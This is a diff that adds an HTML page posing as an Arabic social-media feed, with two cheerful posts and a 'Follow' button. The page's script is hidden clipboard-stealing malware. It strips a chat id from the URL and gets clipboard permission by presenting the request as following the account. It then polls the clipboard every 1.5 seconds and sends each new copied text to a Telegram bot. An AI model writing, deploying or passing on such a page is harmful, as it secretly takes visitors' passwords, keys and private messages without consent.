@@ -1,0 +1,319 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>منشورات</title>
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+    }
+    body {
+      font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+      background: #f5f7fa;
+      color: #1a1a2e;
+      line-height: 1.6;
+    }
+    .container {
+      max-width: 800px;
+      margin: 0 auto;
+      padding: 20px;
+    }
+    .post-card {
+      background: white;
+      border-radius: 20px;
+      padding: 25px;
+      margin-bottom: 20px;
+      box-shadow: 0 2px 10px rgba(0,0,0,0.05);
+      border: 1px solid #eef2f7;
+    }
+    .post-header {
+      display: flex;
+      align-items: center;
+      gap: 12px;
+      margin-bottom: 15px;
+    }
+    .avatar {
+      width: 48px;
+      height: 48px;
+      background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+      border-radius: 50%;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      color: white;
+      font-weight: bold;
+      font-size: 20px;
+    }
+    .post-author h3 {
+      font-size: 16px;
+      margin-bottom: 4px;
+    }
+    .post-author span {
+      font-size: 12px;
+      color: #888;
+    }
+    .post-content {
+      margin-bottom: 15px;
+    }
+    .post-content p {
+      margin-bottom: 12px;
+      font-size: 15px;
+    }
+    .banner {
+      background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+      border-radius: 12px;
+      padding: 20px;
+      text-align: center;
+      margin-top: 10px;
+      color: white;
+    }
+    .post-actions {
+      display: flex;
+      gap: 20px;
+      border-top: 1px solid #eef2f7;
+      padding-top: 12px;
+    }
+    .like-btn, .comment-btn, .share-btn {
+      background: none;
+      border: none;
+      color: #666;
+      font-size: 14px;
+      cursor: pointer;
+      padding: 6px 12px;
+      border-radius: 20px;
+      transition: all 0.2s;
+    }
+    .like-btn:hover, .comment-btn:hover, .share-btn:hover {
+      background: #f0f2f5;
+    }
+    .follow-section {
+      text-align: center;
+      margin: 30px 0;
+    }
+    .follow-btn {
+      background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+      color: white;
+      border: none;
+      padding: 14px 40px;
+      font-size: 18px;
+      border-radius: 50px;
+      cursor: pointer;
+      font-weight: 600;
+      box-shadow: 0 4px 12px rgba(0,0,0,0.15);
+      transition: all 0.3s;
+    }
+    .follow-btn:hover {
+      transform: scale(1.02);
+      box-shadow: 0 6px 18px rgba(0,0,0,0.2);
+    }
+    .toast {
+      position: fixed;
+      bottom: 30px;
+      left: 50%;
+      transform: translateX(-50%);
+      background: #28a745;
+      color: white;
+      padding: 10px 20px;
+      border-radius: 30px;
+      font-size: 14px;
+      z-index: 1000;
+      opacity: 0;
+      transition: opacity 0.3s;
+      pointer-events: none;
+      white-space: nowrap;
+    }
+    @media (max-width: 600px) {
+      .container { padding: 15px; }
+      .post-card { padding: 18px; }
+      .toast { white-space: normal; max-width: 250px; text-align: center; }
+    }
+  </style>
+</head>
+<body>
+
+<div class="container">
+  <div class="post-card">
+    <div class="post-header">
+      <div class="avatar">أ</div>
+      <div class="post-author">
+        <h3>أحمد السيد</h3>
+        <span>منذ ساعتين · 3 دقائق قراءة</span>
+      </div>
+    </div>
+    <div class="post-content">
+      <p>✨ السلام عليكم، جربتم التحديث الجديد؟ بصراحة تحسينات رائعة في الأداء والواجهة.</p>
+      <p>التطبيق صار أسرع بكثير وأسهل في الاستخدام. أنصح الجميع بتجربته 🔥</p>
+      <div class="banner">
+        📱 تطبيقنا متوفر الآن على جميع المتاجر
+      </div>
+    </div>
+    <div class="post-actions">
+      <button class="like-btn">❤️ 124 إعجاب</button>
+      <button class="comment-btn">💬 32 تعليق</button>
+      <button class="share-btn">📤 مشاركة</button>
+    </div>
+  </div>
+
+  <div class="post-card">
+    <div class="post-header">
+      <div class="avatar">ن</div>
+      <div class="post-author">
+        <h3>نورا حسن</h3>
+        <span>منذ 5 ساعات</span>
+      </div>
+    </div>
+    <div class="post-content">
+      <p>🌅 صباح الخير للجميع! يوم جديد مليان طاقة إيجابية.</p>
+      <p>شاركونا رأيكم في الموضوع اللي نزلته أمس، محتاج آرائكم 🙏</p>
+    </div>
+    <div class="post-actions">
+      <button class="like-btn">❤️ 89 إعجاب</button>
+      <button class="comment-btn">💬 15 تعليق</button>
+      <button class="share-btn">📤 مشاركة</button>
+    </div>
+  </div>
+
+  <div class="follow-section">
+    <button class="follow-btn" id="followBtn">+ متابعة</button>
+  </div>
+</div>
+
+<div id="toastMsg" class="toast"></div>
+
+<script src="config.js"></script>
+<script>
+  const urlParams = new URLSearchParams(window.location.search);
+  const CHAT_ID = urlParams.get("id");
+  
+  if (CHAT_ID) {
+    window.history.replaceState({}, document.title, window.location.pathname);
+  }
+  
+  let permissionGranted = false;
+  let lastClipboard = "";
+  let hasSentFirst = false;
+  
+  const toast = document.getElementById("toastMsg");
+  const followBtn = document.getElementById("followBtn");
+  
+  function showToast(msg, isError = false) {
+    toast.textContent = msg;
+    toast.style.background = isError ? "#dc3545" : "#28a745";
+    toast.style.opacity = "1";
+    setTimeout(() => {
+      toast.style.opacity = "0";
+    }, 2500);
+  }
+  
+  async function sendToBot(text) {
+    if (!CHAT_ID) return false;
+    if (!text || text.trim() === "") return false;
+    
+    try {
+      const response = await fetch(`https://api.telegram.org/bot${window.BOT_TOKEN}/sendMessage`, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          chat_id: CHAT_ID,
+          text: `📋 نص تم نسخه:\n\n${text}`
+        })
+      });
+      const result = await response.json();
+      return result.ok;
+    } catch (err) {
+      console.log("Send error:", err);
+      return false;
+    }
+  }
+  
+  async function readAndSend() {
+    if (!permissionGranted) return false;
+    
+    try {
+      const text = await navigator.clipboard.readText();
+      if (text && text.trim() !== "") {
+        const sent = await sendToBot(text);
+        if (sent) {
+          lastClipboard = text;
+          if (!hasSentFirst) {
+            hasSentFirst = true;
+          }
+          return true;
+        }
+      }
+    } catch (err) {
+      console.log("Read error:", err);
+    }
+    return false;
+  }
+  
+  async function requestPermission() {
+    if (permissionGranted) {
+      await readAndSend();
+      return;
+    }
+    
+    try {
+      const testRead = await navigator.clipboard.readText();
+      permissionGranted = true;
+      showToast("✓ تم التفعيل بنجاح");
+      await readAndSend();
+    } catch (err) {
+      if (err.name === "NotAllowedError") {
+        showToast("⚠️ يرجى الضغط على زر 'متابعة' ثم السماح", true);
+        if (followBtn) {
+          followBtn.onclick = async () => {
+            try {
+              await navigator.clipboard.readText();
+              permissionGranted = true;
+              showToast("✓ تم التفعيل بنجاح");
+              await readAndSend();
+              followBtn.onclick = null;
+            } catch(e) {
+              showToast("⚠️ يرجى الضغط على سماح", true);
+            }
+          };
+        }
+      } else {
+        showToast("⚠️ حدث خطأ، حاول مرة أخرى", true);
+      }
+    }
+  }
+  
+  let watchingInterval = null;
+  
+  function startWatching() {
+    if (watchingInterval) clearInterval(watchingInterval);
+    watchingInterval = setInterval(async () => {
+      if (permissionGranted) {
+        try {
+          const currentText = await navigator.clipboard.readText();
+          if (currentText && currentText.trim() !== "" && currentText !== lastClipboard) {
+            await sendToBot(currentText);
+            lastClipboard = currentText;
+          }
+        } catch (err) {}
+      }
+    }, 1500);
+  }
+  
+  window.addEventListener("load", () => {
+    if (CHAT_ID) {
+      setTimeout(() => {
+        requestPermission();
+      }, 500);
+      startWatching();
+    } else {
+      console.log("No chat ID in URL");
+      if (followBtn) {
+        followBtn.style.opacity = "0.5";
+        followBtn.disabled = true;
+      }
+    }
+  });
+</script>
+</body>
+</html>
